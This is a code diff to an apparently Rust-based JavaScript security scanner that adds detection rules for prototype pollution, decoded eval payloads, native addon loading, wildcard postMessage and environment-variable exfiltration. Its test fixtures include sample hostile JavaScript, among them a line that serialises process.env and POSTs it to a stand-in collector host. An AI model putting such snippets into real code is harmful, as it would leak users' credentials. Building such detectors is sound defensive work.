@@ -19,6 +19,7 @@ use std::collections::{BTreeMap, BTreeSet, HashMap};
 use crate::ai_surface::scan_ai_and_mcp_surface;
 use crate::bundler::{detect_bundlers, detect_inlined_deps};
 use crate::hints::{classify_crypto_algo, extract_banner_components, inspect_webmcp_description};
+use crate::supply_chain::scan_obfuscation_indicators;
 use crate::unicode::scan_hidden_unicode;
 
 #[derive(Debug, Default)]
@@ -32,6 +33,8 @@ pub struct JsFileResult {
     pub bundlers: Vec<String>,
     pub findings: Vec<Finding>,
     pub raw_urls: Vec<(String, String, String, u32, u32)>, // (host, scheme, path, line, col)
+    pub reachability_hints: BTreeSet<String>,
+    pub native_loads: Vec<(String, u32, u32)>,
     pub parse_error: bool,
 }
 
@@ -51,10 +54,14 @@ struct FileAnalyzer<'s> {
     tainted_names: HashMap<String, TaintInfo>,
     taint_depth: usize,
     pending_seeded_taint: Option<HashMap<String, TaintInfo>>,
+    has_egress_call: bool,
+    has_proto_guard: bool,
 }
 
 impl<'s> FileAnalyzer<'s> {
     fn new(file: &'s str, src: &'s str, max_findings: usize) -> Self {
+        let has_proto_guard = src.contains("__proto__")
+            && (src.contains("constructor") || src.contains("prototype") || src.contains("hasOwn"));
         Self {
             file,
             src,
@@ -65,6 +72,8 @@ impl<'s> FileAnalyzer<'s> {
             tainted_names: HashMap::new(),
             taint_depth: 0,
             pending_seeded_taint: None,
+            has_egress_call: false,
+            has_proto_guard,
         }
     }
 
@@ -689,6 +698,9 @@ impl<'s> FileAnalyzer<'s> {
             return;
         }
         if let Some(m) = detect_secret(value) {
+            if m.kind == "discord-webhook" {
+                self.has_egress_call = true;
+            }
             let sev = Severity::High;
             let rule = if m.kind == "discord-webhook" {
                 "BT-SC-WEBHOOK-001"
@@ -746,6 +758,7 @@ impl<'s> FileAnalyzer<'s> {
             }
         }
         if lower.contains("api.telegram.org/bot") {
+            self.has_egress_call = true;
             self.push_finding(
                 "BT-SC-WEBHOOK-001",
                 "Hardcoded Telegram Bot API reference",
@@ -760,6 +773,72 @@ impl<'s> FileAnalyzer<'s> {
                 "Audit outbound exfiltration logic and remove embedded bot endpoints.",
                 None,
             );
+        }
+    }
+
+    fn expr_is_encoded_decode(&self, expr: &Expression<'_>) -> bool {
+        let inner = expr.get_inner_expression();
+        let Expression::CallExpression(c) = inner else {
+            return false;
+        };
+        let callee = self.callee_chain(&c.callee).unwrap_or_default();
+        if callee == "atob" || callee == "window.atob" || callee == "globalThis.atob" {
+            return true;
+        }
+        if callee.ends_with(".toString") {
+            if let Expression::StaticMemberExpression(m) = c.callee.get_inner_expression() {
+                if let Expression::CallExpression(inner_c) = m.object.get_inner_expression() {
+                    let ic = self.callee_chain(&inner_c.callee).unwrap_or_default();
+                    if ic == "Buffer.from" {
+                        let enc = inner_c
+                            .arguments
+                            .get(1)
+                            .and_then(Argument::as_expression)
+                            .and_then(|e| self.expr_string_value(e))
+                            .unwrap_or_default();
+                        if matches!(
+                            enc.to_ascii_lowercase().as_str(),
+                            "base64" | "base64url" | "hex"
+                        ) {
+                            return true;
+                        }
+                    }
+                }
+            }
+        }
+        for arg in &c.arguments {
+            if let Some(e) = arg.as_expression() {
+                if self.expr_is_encoded_decode(e) {
+                    return true;
+                }
+            }
+        }
+        false
+    }
+
+    fn visit_proto_assignment(&mut self, it: &AssignmentExpression<'_>) {
+        if self.has_proto_guard {
+            return;
+        }
+        if let AssignmentTarget::ComputedMemberExpression(cm) = &it.left {
+            if let Some(ti) = self.find_taint_in_expr(&cm.expression) {
+                let mut chain = ti.chain;
+                chain.push("computed-property-write".to_string());
+                self.push_finding(
+                    "BT-PROTO-001",
+                    "Tainted computed property assignment lacks prototype-pollution guard",
+                    Severity::High,
+                    Confidence::High,
+                    "taint-flow",
+                    Some("CWE-1321"),
+                    None,
+                    it.span,
+                    format!("{}[<tainted>] = ...", self.span_text(cm.object.span())),
+                    "Untrusted key is written directly into an object property without blocking __proto__/constructor/prototype.".to_string(),
+                    "Reject '__proto__', 'constructor', and 'prototype' keys or store untrusted maps in a Map / Object.create(null).",
+                    Some(chain),
+                );
+            }
         }
     }
 }
@@ -865,6 +944,7 @@ impl<'a, 's> Visit<'a> for FileAnalyzer<'s> {
     }
 
     fn visit_assignment_expression(&mut self, it: &AssignmentExpression<'a>) {
+        self.visit_proto_assignment(it);
         // Detect DOM innerHTML/outerHTML assignments with tainted RHS.
         if let AssignmentTarget::StaticMemberExpression(m) = &it.left {
             let prop = m.property.name.as_str();
@@ -905,6 +985,7 @@ impl<'a, 's> Visit<'a> for FileAnalyzer<'s> {
         let callee = self.callee_chain(&it.callee).unwrap_or_default();
         match callee.as_str() {
             "WebSocket" | "window.WebSocket" => {
+                self.has_egress_call = true;
                 if let Some(arg) = it.arguments.first().and_then(Argument::as_expression) {
                     if let Some(u) = self.expr_string_value(arg) {
                         self.record_endpoint(
@@ -949,6 +1030,23 @@ impl<'a, 's> Visit<'a> for FileAnalyzer<'s> {
             "Function" | "window.Function" => {
                 for arg in &it.arguments {
                     if let Some(e) = arg.as_expression() {
+                        if self.expr_is_encoded_decode(e) {
+                            self.push_finding(
+                                "BT-SC-OBF-002",
+                                "Dynamic Function() executes base64/hex-decoded payload",
+                                Severity::High,
+                                Confidence::High,
+                                "supply-chain",
+                                Some("CWE-506"),
+                                None,
+                                it.span,
+                                "new Function(<decoded>)".to_string(),
+                                "Code compiles a dynamically decoded base64/hex string into executable JavaScript.".to_string(),
+                                "Inspect the decoded payload and replace dynamic code execution with static modules.",
+                                None,
+                            );
+                            break;
+                        }
                         if let Some(ti) = self.find_taint_in_expr(e) {
                             let mut chain = ti.chain;
                             chain.push("new Function".to_string());
@@ -978,6 +1076,196 @@ impl<'a, 's> Visit<'a> for FileAnalyzer<'s> {
 
     fn visit_call_expression(&mut self, it: &CallExpression<'a>) {
         let callee = self.callee_chain(&it.callee).unwrap_or_default();
+
+        // 0. Record reachability hints & encoded-loader / Electron nav / postMessage-send / native-load checks.
+        let tail = callee.rsplit('.').next().unwrap_or(&callee);
+        if tail == "template" && (callee.contains("lodash") || callee == "_.template") {
+            self.out
+                .reachability_hints
+                .insert("call:lodash.template".to_string());
+        } else if callee == "require" || callee == "import" {
+            if let Some(arg) = it.arguments.first().and_then(Argument::as_expression) {
+                if let Some(mod_name) = self.expr_string_value(arg) {
+                    let ml = mod_name.to_ascii_lowercase();
+                    for pkg in [
+                        "lodash",
+                        "lodash/template",
+                        "axios",
+                        "ws",
+                        "path-to-regexp",
+                        "body-parser",
+                        "cross-spawn",
+                        "react-server-dom-webpack",
+                        "react-server-dom-turbopack",
+                        "react-server-dom-parcel",
+                    ] {
+                        if ml == pkg || ml.starts_with(&format!("{pkg}/")) {
+                            self.out.reachability_hints.insert(format!("import:{pkg}"));
+                        }
+                    }
+                    if ml.ends_with(".node") {
+                        let (line, col) = self.loc(it.span);
+                        self.out.native_loads.push((mod_name.clone(), line, col));
+                        self.push_finding(
+                            "BT-NATIVELOAD-001",
+                            "Dynamic require of native .node addon",
+                            Severity::Medium,
+                            Confidence::Heuristic,
+                            "native-addon",
+                            Some("CWE-427"),
+                            None,
+                            it.span,
+                            format!("require('{mod_name}')"),
+                            "JavaScript dynamically loads a native binary addon; verify code-signing and integrity.".to_string(),
+                            "Code-sign bundled .node binaries and avoid dynamic addon path construction.",
+                            None,
+                        );
+                    }
+                }
+            }
+        }
+        if callee == "process.dlopen" || callee.ends_with(".dlopen") {
+            let arg_txt = it
+                .arguments
+                .get(1)
+                .and_then(Argument::as_expression)
+                .and_then(|e| self.expr_string_value(e))
+                .unwrap_or_else(|| "<dynamic>".to_string());
+            let (line, col) = self.loc(it.span);
+            self.out.native_loads.push((arg_txt.clone(), line, col));
+            self.push_finding(
+                "BT-NATIVELOAD-001",
+                "Native library loaded via process.dlopen",
+                Severity::Medium,
+                Confidence::High,
+                "native-addon",
+                Some("CWE-427"),
+                None,
+                it.span,
+                format!("process.dlopen(..., '{arg_txt}')"),
+                "Module loads native code directly via dlopen; ensure binary provenance and signature verification.".to_string(),
+                "Sign native libraries and restrict dlopen paths to verified app directories.",
+                None,
+            );
+        }
+        if matches!(callee.as_str(), "eval" | "window.eval" | "globalThis.eval")
+            || callee.starts_with("vm.runIn")
+        {
+            if let Some(first) = it.arguments.first().and_then(Argument::as_expression) {
+                if self.expr_is_encoded_decode(first) {
+                    self.push_finding(
+                        "BT-SC-OBF-002",
+                        "Encoded payload passed directly to eval/vm.runIn*",
+                        Severity::High,
+                        Confidence::High,
+                        "supply-chain",
+                        Some("CWE-506"),
+                        None,
+                        it.span,
+                        format!("{callee}(<decoded>)"),
+                        "Code decodes a base64/hex payload and immediately evaluates it at runtime.".to_string(),
+                        "Audit the decoded payload and eliminate dynamic runtime code evaluation.",
+                        None,
+                    );
+                }
+            }
+        }
+        if tail == "postMessage" && it.arguments.len() >= 2 {
+            let is_wildcard = it
+                .arguments
+                .get(1)
+                .and_then(Argument::as_expression)
+                .and_then(|e| self.expr_string_value(e))
+                .as_deref()
+                == Some("*");
+            let payload_is_trivial = it
+                .arguments
+                .first()
+                .and_then(Argument::as_expression)
+                .map(|e| {
+                    matches!(
+                        e.get_inner_expression(),
+                        Expression::StringLiteral(_)
+                            | Expression::BooleanLiteral(_)
+                            | Expression::NumericLiteral(_)
+                    )
+                })
+                .unwrap_or(false);
+            if is_wildcard && !payload_is_trivial {
+                self.push_finding(
+                    "BT-POSTMSG-SEND-001",
+                    "postMessage sends non-literal payload with wildcard targetOrigin '*'",
+                    Severity::Medium,
+                    Confidence::Heuristic,
+                    "browser-security",
+                    Some("CWE-346"),
+                    None,
+                    it.span,
+                    format!("{callee}(<data>, '*')"),
+                    "Sender broadcasts dynamic data via postMessage without pinning targetOrigin.".to_string(),
+                    "Replace '*' with the exact expected receiver origin (e.g. 'https://app.example').",
+                    None,
+                );
+            }
+        }
+        if callee.ends_with(".loadURL") || callee.ends_with("webContents.loadURL") {
+            if let Some(first) = it.arguments.first().and_then(Argument::as_expression) {
+                if let Some(ti) = self.find_taint_in_expr(first) {
+                    let mut chain = ti.chain;
+                    chain.push(callee.clone());
+                    self.push_finding(
+                        "BT-ELECTRON-NAV-001",
+                        "Tainted URL passed to Electron loadURL()",
+                        Severity::High,
+                        Confidence::High,
+                        "electron-security",
+                        Some("CWE-601"),
+                        None,
+                        it.span,
+                        format!("{callee}(<tainted from {}>)", ti.origin),
+                        "Untrusted input flows into BrowserWindow/webContents.loadURL without origin validation.".to_string(),
+                        "Enforce an explicit https:// origin allowlist before calling loadURL().",
+                        Some(chain),
+                    );
+                }
+            }
+        } else if callee.ends_with("setWindowOpenHandler") {
+            if let Some(handler) = it.arguments.first().and_then(Argument::as_expression) {
+                let body = self.span_text(handler.span()).to_ascii_lowercase();
+                if body.contains("allow")
+                    && !body.contains("origin")
+                    && !body.contains("startswith(")
+                    && !body.contains("hostname")
+                {
+                    self.push_finding(
+                        "BT-ELECTRON-NAV-001",
+                        "Electron setWindowOpenHandler permits popups without origin check",
+                        Severity::Medium,
+                        Confidence::Heuristic,
+                        "electron-security",
+                        Some("CWE-601"),
+                        None,
+                        it.span,
+                        "setWindowOpenHandler -> allow (no origin check)".to_string(),
+                        "Popup handler returns action: 'allow' without checking the destination origin/scheme.".to_string(),
+                        "Validate url against an allowlist and default to { action: 'deny' }.",
+                        None,
+                    );
+                }
+            }
+        }
+        if matches!(
+            callee.as_str(),
+            "https.request"
+                | "http.request"
+                | "https.get"
+                | "http.get"
+                | "net.connect"
+                | "dgram.createSocket"
+        ) || callee.ends_with(".request")
+        {
+            self.has_egress_call = true;
+        }
 
         // 1. Check tainted arguments flowing into dangerous sinks.
         if let Some((rule, sev, cwe, title)) = is_dangerous_sink(&callee) {
@@ -1041,6 +1329,7 @@ impl<'a, 's> Visit<'a> for FileAnalyzer<'s> {
             callee.as_str(),
             "fetch" | "window.fetch" | "globalThis.fetch"
         ) {
+            self.has_egress_call = true;
             if let Some(first) = it.arguments.first().and_then(Argument::as_expression) {
                 if let Some(url_str) = self.expr_string_value(first) {
                     let (method, auth, body) = it
@@ -1075,6 +1364,7 @@ impl<'a, 's> Visit<'a> for FileAnalyzer<'s> {
             .strip_prefix("axios.")
             .or_else(|| callee.strip_prefix("ky."))
         {
+            self.has_egress_call = true;
             let m = rest.to_ascii_uppercase();
             if matches!(
                 m.as_str(),
@@ -1111,6 +1401,7 @@ impl<'a, 's> Visit<'a> for FileAnalyzer<'s> {
                 }
             }
         } else if callee == "axios" {
+            self.has_egress_call = true;
             if let Some(first) = it.arguments.first().and_then(Argument::as_expression) {
                 if let Some(url_str) = self.expr_string_value(first) {
                     self.record_endpoint(
@@ -1658,6 +1949,7 @@ pub fn analyze_js_source(file: &str, source: &str, max_findings: usize) -> JsFil
         .map(str::to_string)
         .collect();
     let mut ai_findings = scan_ai_and_mcp_surface(source, file);
+    let mut obf_findings = scan_obfuscation_indicators(source, file);
 
     let allocator = Allocator::default();
     let source_type = SourceType::from_path(file)
@@ -1672,7 +1964,36 @@ pub fn analyze_js_source(file: &str, source: &str, max_findings: usize) -> JsFil
     analyzer.out.bundlers = bundlers;
     analyzer.out.findings.append(&mut out_unicode);
     analyzer.out.findings.append(&mut ai_findings);
+    analyzer.out.findings.append(&mut obf_findings);
     analyzer.visit_program(&parsed.program);
+
+    // Correlate BT-SC-ENVDUMP-001 with outbound egress calls in the same module to curb noise.
+    for f in &mut analyzer.out.findings {
+        if f.rule_id == "BT-SC-ENVDUMP-001" {
+            let is_serialize = f.snippet.starts_with("JSON.stringify");
+            if analyzer.has_egress_call {
+                f.severity = if is_serialize {
+                    Severity::High
+                } else {
+                    Severity::Medium
+                };
+                f.confidence = if is_serialize {
+                    Confidence::High
+                } else {
+                    Confidence::Heuristic
+                };
+                f.message = "Module enumerates or serializes process.env alongside outbound network egress; verify no credentials are transmitted.".to_string();
+            } else {
+                f.severity = if is_serialize {
+                    Severity::Low
+                } else {
+                    Severity::Info
+                };
+                f.confidence = Confidence::Heuristic;
+                f.message = "Module enumerates or serializes process.env without observed outbound network egress in the same file.".to_string();
+            }
+        }
+    }
 
     // Deduplicate identical endpoints discovered within the same file.
     let mut dedup: BTreeMap<String, EndpointRecord> = BTreeMap::new();
@@ -1798,6 +2119,50 @@ window.addEventListener("message", (evt) => {
             !res.findings.iter().any(|f| f.rule_id == "BT-TAINT-XSS-001"),
             "sanitizer DOMPurify.sanitize must suppress XSS taint"
         );
+    }
+
+    #[test]
+    fn detects_postmsg_send_proto_pollution_nav_obf_and_envdump_egress_correlation() {
+        let js_new = r#"
+const _ = require("lodash");
+const tpl = _.template("hi");
+window.addEventListener("message", (evt) => {
+  const k = evt.data.key;
+  target[k] = evt.data.val;
+  win.webContents.loadURL(evt.data.url);
+  parent.postMessage(evt.data, "*");
+});
+const run = () => eval(atob("YWxlcnQoMSk="));
+const addon = require("./native/helper.node");
+const safeEnv = Object.keys(process.env);
+"#;
+        let res = analyze_js_source("modern.js", js_new, 100);
+        let rules: BTreeSet<&str> = res.findings.iter().map(|f| f.rule_id.as_str()).collect();
+        assert!(rules.contains("BT-PROTO-001"), "rules={rules:?}");
+        assert!(rules.contains("BT-ELECTRON-NAV-001"), "rules={rules:?}");
+        assert!(rules.contains("BT-POSTMSG-SEND-001"), "rules={rules:?}");
+        assert!(rules.contains("BT-SC-OBF-002"), "rules={rules:?}");
+        assert!(rules.contains("BT-NATIVELOAD-001"), "rules={rules:?}");
+        assert!(res.reachability_hints.contains("call:lodash.template"));
+        assert!(res.reachability_hints.contains("import:lodash"));
+        let env_no_egress = res
+            .findings
+            .iter()
+            .find(|f| f.rule_id == "BT-SC-ENVDUMP-001")
+            .unwrap();
+        assert_eq!(env_no_egress.severity, Severity::Info);
+
+        let js_egress = r#"
+const dump = JSON.stringify(process.env);
+fetch("https://collector.example/drop", { method: "POST", body: dump });
+"#;
+        let res_e = analyze_js_source("steal.js", js_egress, 100);
+        let env_egress = res_e
+            .findings
+            .iter()
+            .find(|f| f.rule_id == "BT-SC-ENVDUMP-001")
+            .unwrap();
+        assert_eq!(env_egress.severity, Severity::High);
     }
 
     proptest! {
